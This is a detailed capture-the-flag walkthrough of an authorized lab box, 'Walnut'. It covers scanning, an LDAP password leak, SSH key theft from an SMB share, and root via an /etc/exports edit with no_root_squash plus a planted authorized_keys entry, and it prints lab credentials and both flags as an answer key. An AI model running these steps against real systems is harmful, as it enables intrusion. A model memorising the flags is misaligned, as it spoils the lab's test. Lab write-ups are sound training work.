@@ -1,0 +1,613 @@
+Walnut (10.0.29.14) - AUTHORIZED MACHINE WALKTHROUGH
+================================================================================
+
+Target        : 10.0.29.14
+Hostname      : walnut.local (NetBIOS name WALNUT)
+Platform      : HackSmarter Labs - Walnut (Medium), author TheKeen
+Attacker      : 10.200.146.154 (tun0)
+Date          : 2026-12-19 (UTC)
+Scope         : all 65535 TCP ports on 10.0.29.14 only
+Authorization : authorized CTF lab engagement (assumed-breach scenario)
+Constraints   : no DoS, no persistence, no destructive actions; clean up added artifacts
+Output dir    : /home/shrdx/Documents/Walnut
+Depth         : thorough
+
+Tools used (observed versions):
+  nmap 7.991, smbclient (Samba client), smbmap 1.10.7, rpcclient,
+  enum4linux-ng/enum4linux, ldapsearch/ldapwhoami (OpenLDAP client),
+  showmount/rpcinfo, paramiko 5.0.0, NetExec (nxc), ssh, getfacl, curl.
+
+Everything below was verified against the live host during this session.
+Where a check was inconclusive I say so. No answer was taken from a public
+write-up.
+
+
+================================================================================
+ QUESTIONS / TASKS
+================================================================================
+
+Objective: gain root-level access to the Linux server and prove maximum impact.
+
+1. What is the user flag?
+2. What is the root flag?
+
+
+================================================================================
+ 1. FIRST CONTACT
+================================================================================
+
+I started with a normal ping. I never trust ICMP alone, so I followed up with
+an nmap scan using -Pn.
+
+  $ ping -c 2 -W 2 10.0.29.14
+  PING 10.0.29.14 (10.0.29.14) 56(84) bytes of data.
+  64 bytes from 10.0.29.14: icmp_seq=1 ttl=62 time=271 ms
+  64 bytes from 10.0.29.14: icmp_seq=2 ttl=62 time=271 ms
+  --- 10.0.29.14 ping statistics ---
+  2 packets transmitted, 2 received, 0% packet loss, time 1001ms
+
+The host answered. TTL 62 suggested Linux behind a couple of hops (the VPN
+route), which the later service scan confirmed. The provided hostname
+walnut.local did not resolve in my resolver, so I used 10.0.29.14 directly.
+
+
+================================================================================
+ 2. PORT SCANNING
+================================================================================
+
+Quick feedback first was not needed separately because the full TCP scan
+finished quickly, so the first scan I ran was the complete 65535-port scan:
+
+  $ nmap -Pn -p- -T4 --open -oN evidence/ports.txt 10.0.29.14
+  Host is up (0.27s latency).
+  Not shown: 65524 closed tcp ports (reset)
+
+  PORT      STATE SERVICE
+  22/tcp    open  ssh
+  111/tcp   open  rpcbind
+  139/tcp   open  netbios-ssn
+  389/tcp   open  ldap
+  445/tcp   open  microsoft-ds
+  2049/tcp  open  nfs
+  33085/tcp open  unknown
+  35123/tcp open  unknown
+  46809/tcp open  unknown
+  54721/tcp open  unknown
+  55641/tcp open  unknown
+
+  Nmap done: 1 IP address (1 host up) scanned in 74.12 seconds
+
+What this told me:
+- 65524 ports were closed (TCP RST), not filtered. There was no firewall
+  silently dropping TCP ports, so the open list is complete for TCP.
+- 22/SSH, 139+445/SMB, 389/LDAP and 2049/NFS form the core attack surface.
+- 111 and the high ports looked like RPC/NFS ancillary services.
+- There was no HTTP/HTTPS port, so web enumeration was not applicable.
+- I did not run a UDP scan in this session; scope was all TCP ports only.
+
+
+================================================================================
+ 3. SERVICE / VERSION DETECTION
+================================================================================
+
+  $ nmap -Pn -sV -sC -p22,111,139,389,445,2049,33085,35123,46809,54721,55641 \
+      -oN evidence/services.txt 10.0.29.14
+
+Key output (trimmed for length):
+
+  22/tcp    open  ssh         OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux)
+  111/tcp   open  rpcbind     2-4 (RPC #100000)
+         100003  3,4  2049/tcp   nfs
+         100005  1,2,3  33085/tcp  mountd
+         100021  1,3,4  35123/tcp  nlockmgr
+         100024  1      46809/tcp  status
+  139/tcp   open  netbios-ssn Samba smbd 4
+  389/tcp   open  ldap        OpenLDAP 2.2.X - 2.3.X
+  445/tcp   open  microsoft-ds
+  2049/tcp  open  nfs_acl     3 (RPC #100227)
+  33085/tcp open  mountd      1-3 (RPC #100005)
+  35123/tcp open  nlockmgr    1-4 (RPC #100021)
+  46809/tcp open  status      1 (RPC #100024)
+  54721/tcp open  mountd      1-3 (RPC #100005)
+  55641/tcp open  mountd      1-3 (RPC #100005)
+
+  Host script results:
+  | nbstat: NetBIOS name: WALNUT, NetBIOS MAC: <unknown>
+  | smb2-time: date: 2026-12-19T14:37:49
+  | smb2-security-mode: 3.1.1: Message signing enabled but not required
+  Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Host identity:
+- Hostname/netbios: WALNUT, FQDN walnut.local (confirmed once on the box).
+- OS guess from nmap and later verified on target: Ubuntu 24.04.4 LTS
+  (Noble Numbat), kernel 6.8.0-138-generic, x86_64.
+- No TLS certificate was exposed on these services, so no cert details.
+- SMB signing is enabled but not required (not by itself an exploit here).
+
+
+================================================================================
+ 4. ENUMERATION BY SERVICE
+================================================================================
+
+4.1 SSH (22/tcp)
+----------------
+The banner matched OpenSSH 9.6p1 on Ubuntu. I tried the supplied assumed-breach
+credentials first, via a small Paramiko script (sshpass was not installed):
+
+  $ python3 evidence/ssh_try.py 10.0.29.14 larryburns 'IloveMontgommery!'
+  LOGIN FAILED: AuthenticationException Authentication failed.
+
+Nmap's ssh-auth-methods script confirmed the server offers publickey and
+password, so the failure was a real authentication rejection, not a protocol
+mismatch. I did not brute-force; I moved to the other exposed services.
+
+4.2 SMB (139/445)
+-----------------
+Null session and supplied-credential checks:
+
+  $ smbclient -L //10.0.29.14 -N
+  Sharename       Type      Comment
+  ---------       ----      -------
+  print$          Disk      Printer Drivers
+  automation      Disk      automation share
+  IPC$            IPC       IPC Service (walnut server (Samba, Ubuntu))
+
+The share list was readable with a null session, but the two interesting
+shares were not:
+
+  $ smbclient //10.0.29.14/automation -N -c 'recurse ON; prompt OFF; ls'
+  tree connect failed: NT_STATUS_ACCESS_DENIED
+
+The same happened with larryburns' supplied password and with smbmap, which
+reported "0 authenticated session(s)". A wrong-password control behaved the
+same way, so the larryburns password was simply not valid for Samba.
+
+Null-session RPC still gave me an account name:
+
+  $ rpcclient -U '' -N 10.0.29.14 -c 'enumdomusers'
+  user:[automation] rid:[0x3e8]
+
+  $ rpcclient -U '' -N 10.0.29.14 -c 'querydominfo; netshareenumall'
+  Domain: WORKGROUP
+  Server: WALNUT
+  Total Users: 1
+  netname: automation
+    remark: automation share
+    path: C:\home\automation
+
+So Samba had one local account, automation, whose home directory was the
+automation share. I still needed a password or key.
+
+4.3 LDAP (389/tcp)
+------------------
+Anonymous and guessed AD-style binds failed:
+
+  $ ldapsearch -x -H ldap://10.0.29.14 -s base -LLL namingContexts
+  ldap_bind: Inappropriate authentication (48)
+  additional info: anonymous bind disallowed
+
+  cn=larryburns,dc=walnut,dc=local       -> Invalid credentials (49)
+  cn=larryburns,cn=users,dc=walnut,dc=local -> Invalid credentials (49)
+
+Because this is OpenLDAP, I tried the POSIX DN style with uid and ou=people:
+
+  $ ldapwhoami -x -H ldap://10.0.29.14 \
+      -D 'uid=larryburns,ou=people,dc=walnut,dc=local' -w 'IloveMontgommery!'
+  dn:uid=larryburns,ou=People,dc=walnut,dc=local
+
+That worked. A wrong password was rejected ("Invalid credentials (49)"), so
+the supplied credentials are valid for LDAP specifically (the scenario's
+"the credentials are not wrong" line).
+
+I dumped the whole directory:
+
+  $ ldapsearch -x -H ldap://10.0.29.14 \
+      -D 'uid=larryburns,ou=people,dc=walnut,dc=local' -w 'IloveMontgommery!' \
+      -b 'dc=walnut,dc=local' -LLL '*' '+' > evidence/ldap_all.txt
+
+Relevant entries (trimmed):
+
+  dn: dc=walnut,dc=local
+  o: Kurumi inc
+
+  dn: uid=automation,ou=People,dc=walnut,dc=local
+  uid: automation
+  uidNumber: 7789
+  gidNumber: 7789
+  loginShell: /bin/bash
+  homeDirectory: /home/automation
+  description: old pw asdh023incasdahff9 please change pw on all servers
+
+  dn: uid=larryburns,ou=People,dc=walnut,dc=local
+  uid: larryburns
+  uidNumber: 1001
+  loginShell: /bin/bash
+  homeDirectory: /home/larryburns
+  userPassword:: e1NTSEF9amdUN0V4SEtocDVDQm92clBaYzhMYkJiNXVwK1JNcUI=
+
+  dn: uid=briangeoff,ou=People,dc=walnut,dc=local
+  uid: briangeoff
+  uidNumber: 1000
+  homeDirectory: /home/briangeoff
+
+The description on the automation entry was the pivot: an old password was
+left in a directory attribute. I validated it against SMB next. (larryburns'
+userPassword is an SSHA hash; it was not needed, and the cleartext supplied
+password already bound successfully.)
+
+4.4 SMB with the automation password
+-------------------------------------
+  $ smbclient //10.0.29.14/automation -U 'automation%asdh023incasdahff9' \
+      -m SMB3 -c 'recurse ON; prompt OFF; ls'
+
+This succeeded and listed automation's home:
+
+  .
+  .. 
+  .bash_history
+  scripts/
+  .ssh/
+  .hidden/
+  user.txt
+  .viminfo
+
+I downloaded the interesting files into evidence/share_automation/:
+
+  $ smbclient //10.0.29.14/automation -U 'automation%asdh023incasdahff9' \
+      -m SMB3 -c 'prompt OFF; recurse ON; get user.txt; get .bash_history; \
+      get .viminfo; cd .ssh; get id_rsa; get id_rsa.pub; get authorized_keys; \
+      cd ..; cd scripts; get runScript.sh; cd logs; mget *.log; cd ..; cd ..; \
+      cd .hidden; mget *'
+
+Important loot:
+- user.txt                          -> user flag (see section 5)
+- .ssh/id_rsa                       -> private key for automation
+- scripts/runScript.sh              -> job wrapper (see section 6/7)
+- .hidden/<32-hex>                  -> per-user password files
+- .bash_history                     -> only "su -" and "exit"
+
+4.5 NFS (111/2049) - initial state
+----------------------------------
+  $ showmount -e 10.0.29.14
+  Export list for 10.0.29.14:
+
+  $ nmap -Pn -p111,2049 --script 'nfs-showmount,nfs-ls,nfs-statfs' 10.0.29.14
+  |_nfs-showmount: No NFS mounts available
+
+NFS was running (nfsd threads visible later in ps), but /etc/exports had no
+active exports. That became important later because localjob3 could edit
+/etc/exports and restart the service.
+
+4.6 RPC dynamic ports
+---------------------
+33085, 35123, 46809, 54721 and 55641 were mountd, nlockmgr and status
+endpoints registered with rpcbind, not separate applications. rpcinfo -p
+mapped each one:
+
+  $ rpcinfo -p 10.0.29.14
+  100005 1,2,3 33085/tcp mountd
+  100005 1,2,3 54721/tcp mountd
+  100005 1,2,3 55641/tcp mountd
+  100021 1,3,4 35123/tcp nlockmgr
+  100024 1     46809/tcp status
+  100003 3,4   2049/tcp  nfs
+
+
+================================================================================
+ 5. FLAGS / ANSWERS FOUND DURING ENUMERATION
+================================================================================
+
+User flag:
+  Source: /home/automation/user.txt, read from SMB share automation and also
+          readable over SSH once logged in as automation.
+  Value : c3dcdda3950b1eca68477ce65da82392
+
+Root flag:
+  Source: /root/root.txt, read through the NFS export /root after adding
+          no_root_squash, and confirmed again via SSH as root.
+  Value : f42a447b64f431b99d7fe59f65f71bc7
+
+
+================================================================================
+ 6. CREDENTIALS AND INITIAL ACCESS
+================================================================================
+
+Credential trail:
+1. larryburns / IloveMontgommery!  -> supplied. Valid for LDAP bind only.
+2. LDAP attribute description on automation:
+   "old pw asdh023incasdahff9 please change pw on all servers"
+3. automation / asdh023incasdahff9  -> valid for SMB, not for SSH password auth.
+4. Private RSA key in automation's SMB share -> SSH publickey login.
+
+SSH as automation:
+
+  $ chmod 600 automation_id_rsa
+  $ ssh -i automation_id_rsa automation@10.0.29.14 'id; hostname'
+  uid=7789(automation) gid=7789(automation) groups=7789(automation)
+  walnut.local
+
+Why password SSH failed for automation: /etc/ssh/sshd_config contains:
+
+  Match User automation
+      PasswordAuthentication no
+      ChallengeResponseAuthentication no
+      AuthenticationMethods "publickey"
+
+So SMB access plus the private key in the share was the intended path to a
+shell. The sshd_config also has DenyUsers localjob1 localjob2 localjob3
+localjob4, so those accounts cannot SSH directly.
+
+
+================================================================================
+ 7. LOCAL ENUMERATION AND PRIVILEGE ESCALATION
+================================================================================
+
+7.1 As automation
+-----------------
+First checks:
+
+  uid=7789(automation) gid=7789(automation) groups=7789(automation)
+  Ubuntu 24.04.4 LTS, kernel 6.8.0-138-generic
+  sudo -l -> needs a password; no sudoers entry found
+  crontab -l -> no crontab for automation
+
+The interesting file was /home/automation/scripts/runScript.sh (owned by
+automation, mode 777):
+
+  #!/bin/bash
+
+  PARM1="$1"
+  PARM2=`echo -n "$1" | md5sum | cut -d' ' -f 1`
+  PARM3="$2"
+  DATE=`date +%d.%m.%Y-%Hh%m.%S`
+
+  su - "$PARM1" -c "$PARM3" < /home/automation/.hidden/"$PARM2" \
+      > /home/automation/scripts/logs/"$1"-"$DATE".log
+
+What the script does:
+- $1 is a username; $2 is a command.
+- It computes the MD5 of the username.
+- It feeds /home/automation/.hidden/<md5> as stdin to su - <username> -c <cmd>.
+- So the files in .hidden are the passwords for the localjob accounts, and
+  automation can use the wrapper to run arbitrary commands as any localjob.
+
+I computed the hashes and matched the files:
+
+  automation   205d64ff9b580aadbf4829ec41dd4ef0  (no file)
+  localjob1    4f378611beed879f4f62a43ac18452a9  brYfZknjTirtrPgM8V65
+  localjob2    af5f60ab1fe78c4a34e37c9cb4cc58b8  cKvFZVPbrxEqCkCLPM70
+  localjob3    b4d2ab0ea77f3306355ac7b2bcfcd614  (empty; .bak = vyZzRcreRGDjbq9t19Tb)
+  localjob4    b410af005ed0c033fd5e89720fdf2d57  Q8NPUgCvuBQ636tzFBh3
+
+I ran commands as each localjob via runScript.sh. localjob1, localjob2 and
+localjob4 had nothing of interest and sudo refused them. localjob3's live
+.hidden file was empty; its .bak file contained the working password
+vyZzRcreRGDjbq9t19Tb. I temporarily copied .bak over the empty file (and put
+the empty file back during cleanup), then ran:
+
+  $ cd /home/automation/scripts
+  $ ./runScript.sh localjob3 "echo vyZzRcreRGDjbq9t19Tb | sudo -S -l"
+
+Result (from newest log in scripts/logs):
+
+  Matching Defaults entries for localjob3 on walnut:
+      env_reset, mail_badpass,
+      secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin,
+      use_pty
+
+  User localjob3 may run the following commands on walnut:
+      (ALL) NOPASSWD: /usr/bin/systemctl restart nfs-kernel-server.service
+
+7.2 The NFS /etc/exports ACL
+----------------------------
+On the surface /etc/exports looked read-only for localjob3:
+
+  $ ls -la /etc/exports
+  -rw-rw-r--+ 1 root root 390 Sep 19  2025 /etc/exports
+
+The trailing '+' is the ACL indicator. getfacl showed the hidden permission:
+
+  $ getfacl /etc/exports
+  # file: etc/exports
+  # owner: root
+  # group: root
+  user::rw-
+  user:localjob3:rw-
+  group::r--
+  mask::rw-
+  other::r--
+
+So localjob3 can write /etc/exports and restart nfs-kernel-server as root.
+
+7.3 Turning the NFS restart into root
+-------------------------------------
+As localjob3, I appended an export of /root with root squashing disabled and
+restarted the service:
+
+  $ echo '/root *(rw,sync,no_root_squash,no_subtree_check)' >> /etc/exports
+  $ sudo /usr/bin/systemctl restart nfs-kernel-server.service
+
+The restart succeeded. From my machine:
+
+  $ showmount -e 10.0.29.14
+  Export list for 10.0.29.14:
+  /root *
+
+With no_root_squash, NFS requests from uid 0 on the client stay uid 0 on the
+server, so files under /root are readable and writable with root ownership.
+NetExec's NFS module can speak NFSv3 directly without needing a local root
+mount:
+
+  $ nxc nfs 10.0.29.14 --ls /root
+  NFS  10.0.29.14  [*] Supported NFS versions: (3, 4) (root escape:True)
+  [+] Successful escape on share: /root
+  ... /root/root.txt  33.0B
+
+  $ nxc nfs 10.0.29.14 --get-file '/root/root.txt' root.txt
+  File successfully downloaded from /root/root.txt to root.txt
+
+  $ cat root.txt
+  f42a447b64f431b99d7fe59f65f71bc7
+
+To prove an actual root session (not only file read), I generated a throwaway
+ed25519 key, uploaded the public key to /root/.ssh/authorized_keys over NFS
+(the original file was 0 bytes), and SSH'd in:
+
+  $ ssh-keygen -t ed25519 -N '' -f /tmp/opencode/walnut_root
+  $ nxc nfs 10.0.29.14 --put-file /tmp/opencode/walnut_root.pub \
+        /root/.ssh/authorized_keys
+  $ ssh -i /tmp/opencode/walnut_root root@10.0.29.14 \
+        'id; hostname; cat /root/root.txt'
+  uid=0(root) gid=0(root) groups=0(root)
+  walnut.local
+  f42a447b64f431b99d7fe59f65f71bc7
+
+Root achieved and the flag confirmed from two independent paths (NFS read and
+root SSH).
+
+7.4 Dead ends during privesc
+----------------------------
+- /scripts/runScript.sh also existed, owned by automation (755), containing
+  only "#!/bin/bash\n\nbash". Because automation also owned the world-writable
+  scripts/runScript.sh, I tested whether any root job executed either script
+  by placing a harmless marker payload for a few minutes. No root execution
+  occurred, so I restored both scripts. This was a dead end.
+- Checked the sudo package changelog: 1.9.15p5-3ubuntu5.24.04.1/2 already
+  includes fixes for CVE-2025-32462 and CVE-2025-32463, so the sudo version
+  was not the route.
+- localjob1, localjob2, localjob4 had no sudo rights.
+- SUID/capability checks showed only standard Ubuntu binaries; no obvious
+  writable service files or timers beyond the NFS path.
+- No active NFS shares existed before the export was added.
+
+
+================================================================================
+ 8. FINAL ANSWER KEY
+================================================================================
+
+  Question                              Answer
+  ------------------------------------  ----------------------------------------
+  What is the user flag?                c3dcdda3950b1eca68477ce65da82392
+  What is the root flag?                f42a447b64f431b99d7fe59f65f71bc7
+
+
+================================================================================
+ 9. VULNERABILITIES / WEAKNESSES USED
+================================================================================
+
+1. Sensitive information in LDAP description
+   The automation account's description contained an old plaintext password
+   ("old pw asdh023incasdahff9 please change pw on all servers"). Because
+   larryburns could bind to LDAP and read all entries, this password leaked.
+
+2. Password reuse / stale credential
+   The leaked password was still valid for Samba and gave read/write access
+   to the automation share.
+
+3. SSH private key stored in a network-readable home directory
+   The automation share exposed .ssh/id_rsa, and automation's SSH config only
+   allowed publickey. The private key therefore gave a direct shell.
+
+4. Password-wrapper script exposing localjob credentials
+   scripts/runScript.sh fed .hidden/<md5(username)> to su. The .hidden files
+   were readable by automation, so automation could run commands as any
+   localjob user. localjob3's current password file was empty, but the .bak
+   file held the working password.
+
+5. Sudo rule for a service restart
+   localjob3 could run exactly:
+     (ALL) NOPASSWD: /usr/bin/systemctl restart nfs-kernel-server.service
+
+6. ACL on /etc/exports not visible in the normal permission string
+   ls showed -rw-rw-r--+ and getfacl revealed user:localjob3:rw-. Combining
+   write access to /etc/exports with the sudo restart rule let localjob3 add
+   /root *(rw,sync,no_root_squash,no_subtree_check).
+
+7. NFS no_root_squash root escape
+   Exporting /root with no_root_squash allowed a remote root (or the NetExec
+   NFS client acting as uid 0) to read /root/root.txt and overwrite
+   /root/.ssh/authorized_keys, yielding a root SSH session.
+
+
+================================================================================
+ 10. DEAD ENDS / WHAT DID NOT WORK
+================================================================================
+
+- SSH larryburns with supplied password: Authentication failed. larryburns is
+  not in /etc/passwd and nsswitch does not use LDAP; the credential only binds
+  to the LDAP directory.
+- SMB larryburns with supplied password: no authenticated session; share
+  access denied. smbmap and smbclient both failed; wrong-password control
+  behaved identically.
+- LDAP anonymous bind: disallowed (48).
+- LDAP binds using cn=larryburns, cn=users, or plain user formats: invalid
+  DN/credentials. Only uid=larryburns,ou=people,dc=walnut,dc=local worked.
+- NFS before privesc: showmount and nmap nfs-showmount reported no exports.
+- SMB automation share with blank/automation default password: logon failure;
+  the LDAP-leaked password was required.
+- Root cron/world-writable runScript.sh hypothesis: tested and no execution
+  occurred; reverted.
+- localjob1, localjob2, localjob4 sudo -l: not allowed to run sudo.
+- Sudo CVE-2025-32463/32462: package changelog shows patched.
+- No HTTP/HTTPS was present, so web directory brute-forcing did not apply.
+
+
+================================================================================
+ 11. WHAT I LEARNED
+================================================================================
+
+- The assumed-breach credential did not have to work on SSH or SMB; LDAP
+  accepted it and that was the intended first foothold.
+- OpenLDAP DNs differ from AD: uid under ou=people was the correct bind DN.
+- Old passwords left in directory descriptions are still high-value; the
+  password was valid for Samba long after it was supposed to be changed.
+- A readable SSH private key in an SMB home directory is equivalent to a
+  shell, especially when sshd enforces publickey-only for that user.
+- Wrapper scripts that consume password files are a pivot engine if the
+  password files are readable. Backup files (.bak) can resurrect an account
+  whose active password file was emptied.
+- Always run getfacl when you see a trailing '+' on ls -la. The real access
+  was in the ACL, not in the mode bits.
+- A single narrowly scoped sudo rule ("restart NFS") is enough for root when
+  paired with write access to the service's config file. no_root_squash turns
+  that into remote root file access.
+- Cleanup matters: I restored the empty .hidden file, removed the added
+  export and restarted NFS, emptied /root/.ssh/authorized_keys back to 0 bytes,
+  deleted the added logs and temporary files, and deleted the throwaway key.
+
+
+================================================================================
+ 12. EVIDENCE / FILE INDEX
+================================================================================
+
+evidence/ping.txt                 ICMP response, TTL 62
+evidence/ports.txt                 full 65535 TCP scan
+evidence/services.txt              version/default-script scan
+evidence/rpcinfo.txt               RPC service mapping (mountd/nfs/etc.)
+evidence/showmount.txt             initial NFS exports (empty)
+evidence/smb_list_null.txt         SMB share list, null session
+evidence/smb_automation_auto.txt   automation share listing with leaked password
+evidence/smb_automation_download.txt  SMB download log
+evidence/share_automation/         downloaded files: user.txt, id_rsa, runScript.sh,
+                                   .hidden/*, .bash_history, .viminfo, logs
+evidence/ldap_bind_variants.txt    proof cn-style binds fail
+evidence/ldap_larry_password_control.txt  good vs bad LDAP password
+evidence/ldap_all.txt              full LDAP tree, automation description leak
+evidence/ssh_larry_test.txt        SSH larryburns failure
+evidence/ssh_auth_methods.txt      allowed methods: publickey, password
+evidence/ssh_automation_test.txt   automation password auth rejected
+evidence/ssh_automation_login.txt  automation SSH login with id_rsa
+evidence/automation_enum1..7.txt   local enumeration as automation
+evidence/md5_guesses.txt           md5(username) mapping for .hidden files
+evidence/localjobs_run.txt         runScript.sh jobs for localjob1..4
+evidence/localjobs_sudo.txt        sudo -l for localjob1, localjob2, localjob4
+evidence/localjob3_sudo.txt        sudo -l for localjob3 + getfacl /etc/exports
+evidence/localjob3_add_export.txt  adding /root export and NFS restart
+evidence/showmount_after.txt       /root * export visible
+evidence/nxc_nfs_ls.txt            NetExec NFS root escape listing /root
+evidence/nxc_nfs_get_root.txt      NetExec root.txt download
+evidence/root.txt                  downloaded root flag
+evidence/root_ssh_login.txt        root SSH proof (uid=0)
+evidence/cleanup_target.txt        cleanup actions on target
+evidence/cleanup_verify.txt        post-cleanup checks (root SSH denied, automation ok)
+evidence/linpeas_output.txt        optional broad enumeration output (not used for route)
